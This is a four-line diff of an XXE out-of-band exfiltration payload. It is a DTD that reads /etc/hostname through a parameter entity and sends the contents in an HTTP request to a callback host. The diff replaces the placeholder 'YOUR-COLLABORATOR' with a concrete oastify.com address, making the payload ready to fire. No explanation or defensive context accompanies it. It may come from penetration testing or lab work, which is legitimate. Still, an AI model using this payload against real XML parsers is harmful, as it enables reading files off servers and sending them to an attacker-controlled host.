@@ -1,4 +1,4 @@
 <!ENTITY % file SYSTEM "file:///etc/hostname">
-<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://YOUR-COLLABORATOR/?x=%file;'>">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://9t3azz02ak08aj00pqsecgnu3l9c20soh.oastify.com/?x=%file;'>">
 %eval;
 %exfil;
